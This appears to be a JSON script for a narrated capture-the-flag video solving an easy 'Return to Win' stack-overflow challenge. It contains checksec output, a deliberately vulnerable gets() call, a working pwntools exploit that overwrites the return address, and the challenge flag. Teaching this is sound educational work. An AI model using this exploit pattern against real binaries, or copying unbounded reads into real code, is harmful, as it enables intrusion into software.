@@ -1,0 +1,26 @@
+{
+  "name": "Return to Win",
+  "category": "pwn / binary exploitation",
+  "difficulty": "Easy",
+  "voice": "en-US-AriaNeural",
+  "scenario": "A tiny 64-bit C binary reads your input into a fixed buffer, and there is a win() function that prints the flag but is never called.",
+  "steps": [
+    {"title": "Recon", "body": "No stack canary, no PIE. The address of win is fixed.",
+     "code": "$ checksec ./vuln\n  Canary : No\n  PIE    : No\n$ nm vuln | grep win\n  0000000000401216 T win"},
+    {"title": "The bug", "body": "gets() reads with no bound into a 64-byte buffer. Classic overflow.",
+     "code": "char buf[64];\ngets(buf);        // no length check"},
+    {"title": "The exploit", "body": "Fill the buffer and saved base pointer, then overwrite the return address with win.",
+     "code": "from pwn import *\np = process('./vuln')\npayload = b'A'*72 + p64(0x401216)\np.sendline(payload)\np.interactive()"}
+  ],
+  "flag": "flag{ret2win}",
+  "takeaway": "An unbounded read plus a fixed win address is the whole exploit. Bound your inputs.",
+  "narration": {
+    "intro": "CTF solve of the day. Return to Win. A classic pwn warm-up that teaches the whole idea of a stack overflow.",
+    "setup": "We get a tiny 64-bit binary. It reads our input into a fixed buffer, and there is a win function that prints the flag, but nothing ever calls it. Our job is to call it ourselves.",
+    "step0": "First, recon. checksec shows no stack canary and no PIE, so addresses are fixed. We grab the address of win. It sits at 0x401216.",
+    "step1": "Here is the bug. The program reads input with gets, into a 64-byte buffer, with no length check. We can write far past the end.",
+    "step2": "So we build the payload. Seventy-two bytes to fill the buffer and the saved base pointer, then the address of win as the new return address. When the function returns, it jumps straight into win.",
+    "flag": "The binary returns into win, it prints the flag, and we are done.",
+    "outro": "An unbounded read plus a fixed target address is the whole exploit. The fix is one line: bound your inputs."
+  }
+}
